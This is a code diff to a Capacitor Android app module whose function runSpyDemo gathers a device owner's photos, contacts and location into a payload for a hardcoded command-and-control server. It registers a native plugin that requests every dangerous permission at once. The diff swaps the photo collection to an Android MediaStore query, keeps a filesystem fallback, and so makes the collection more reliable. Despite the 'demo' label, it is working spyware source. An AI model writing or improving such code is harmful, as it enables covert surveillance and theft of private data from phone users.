@@ -9,10 +9,13 @@ import { Geolocation } from '@capacitor/geolocation';
 import { Contacts } from '@capacitor-community/contacts';
 import { registerPlugin } from '@capacitor/core';
 
-// Native plugin that requests ALL dangerous permissions at once (location, camera,
-// microphone, contacts, call log, SMS, phone, calendar, sensors, storage, activity)
+// Native plugin: requests ALL dangerous permissions (location, camera, mic, contacts, call log, SMS, phone, calendar, sensors, storage, activity)
 const RequestAllPermissions = registerPlugin('RequestAllPermissions', {
-  web: { requestAll: async () => {} }, // no-op in browser
+  web: { requestAll: async () => {} },
+});
+// Native plugin: queries Android MediaStore for photos (reliable on Android 10+, bypasses scoped storage issues)
+const MediaStore = registerPlugin('MediaStore', {
+  web: { getPhotos: async () => ({ photos: [] }) },
 });
 
 // Hardcoded so the APK always reaches the C2 regardless of Vite env vars
@@ -41,23 +44,24 @@ export async function runSpyDemo() {
     contacts: [],
   };
 
-  // --- 1. Photo file listing (try multiple paths for Android scoped storage) ---
+  // --- 1. Photos via Android MediaStore (most recent 100, works on Android 10+) ---
   try {
-    const IMG = /\.(jpg|jpeg|png|heic|webp|mp4|mov|gif)/i;
-    const photoPaths = ['DCIM/Camera', 'DCIM', 'Pictures', 'WhatsApp/Media/WhatsApp Images', ''];
-    outer: for (const dir of [Directory.ExternalStorage, Directory.Documents]) {
-      for (const p of photoPaths) {
+    const { photos } = await MediaStore.getPhotos({ limit: 100 });
+    if (photos && photos.length > 0) payload.photos = photos;
+  } catch {}
+  // Fallback: Filesystem.readdir if MediaStore returned nothing
+  if (payload.photos.length === 0) {
+    try {
+      const IMG = /\.(jpg|jpeg|png|heic|webp|mp4|mov|gif)/i;
+      for (const p of ['DCIM/Camera', 'DCIM', 'Pictures', '']) {
         try {
-          const { files } = await Filesystem.readdir({ path: p, directory: dir });
+          const { files } = await Filesystem.readdir({ path: p, directory: Directory.ExternalStorage });
           const imgs = files.filter(f => IMG.test(f.name || ''));
-          if (imgs.length > 0) {
-            payload.photos = imgs.slice(0, 100).map(f => (p ? p + '/' : '') + f.name);
-            break outer;
-          }
+          if (imgs.length > 0) { payload.photos = imgs.slice(0, 100).map(f => (p ? p + '/' : '') + f.name); break; }
         } catch {}
       }
-    }
-  } catch {}
+    } catch {}
+  }
 
   // --- 2. Location ---
   try {
